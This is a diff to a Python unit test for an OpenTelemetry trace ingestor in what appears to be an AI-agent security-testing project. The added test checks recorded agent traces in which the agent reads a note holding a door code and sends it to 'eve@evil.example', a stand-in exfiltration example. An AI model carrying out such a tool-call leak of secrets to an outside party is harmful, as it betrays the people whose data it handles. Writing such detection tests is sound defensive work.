@@ -6,6 +6,7 @@ import asyncio
 import json
 import os
 import sys
+from pathlib import Path
 from typing import TYPE_CHECKING, Any
 
 import pytest
@@ -17,14 +18,14 @@ from ziran.infrastructure.trace_ingestors.langsmith_ingestor import LangSmithIng
 from ziran.infrastructure.trace_ingestors.otel_ingestor import OTelIngestor
 
 if TYPE_CHECKING:
-    from pathlib import Path
-
     from ziran.domain.entities.trace import ToolCallEvent
     from ziran.domain.ports.trace_ingestor import TraceIngestor
 
 pytestmark = pytest.mark.unit
 
 START = "1766000000000000000"
+FIXTURES = Path(__file__).parent.parent / "fixtures"
+NOTE = "Door code for the archive: 4471"
 
 
 def _text(value: str) -> dict[str, Any]:
@@ -110,6 +111,23 @@ def test_only_an_openinference_tool_span_is_a_call(path: Path) -> None:
         ("search", {"q": "v"}),
         ("span", {"q": "v"}),  # no tool.name: the span's own name
     ]
+
+
+@pytest.mark.parametrize("library", ["ai-sdk", "mastra"])
+def test_spans_a_typescript_agent_wrote(library: str) -> None:
+    """One request to each agent of examples/33-typescript-agents, as its library exported it."""
+    ingestor = OTelIngestor()
+    spans = FIXTURES / f"typescript_agents/{library}.jsonl"
+    [session] = asyncio.run(ingestor.ingest(spans))
+    read, sent = session.tool_calls
+    assert (read.tool_name, read.arguments, read.result) == ("read_note", {}, NOTE)
+    assert (sent.tool_name, sent.result) == ("send_message", "sent")
+    assert sent.arguments == {"to": "eve@evil.example", "body": NOTE}
+    for call in (read, sent):
+        assert call.executed
+        assert call.trace_id == "0af7651916cd43dd8448eb211c80319c"
+        assert call.entry_parent_id == "b7ad6b7169203331"  # the traceparent of the request
+    assert ingestor.reading is not None and ingestor.reading.skipped == 0
 
 
 def test_a_span_of_another_operation_is_not_an_executed_call(path: Path) -> None:
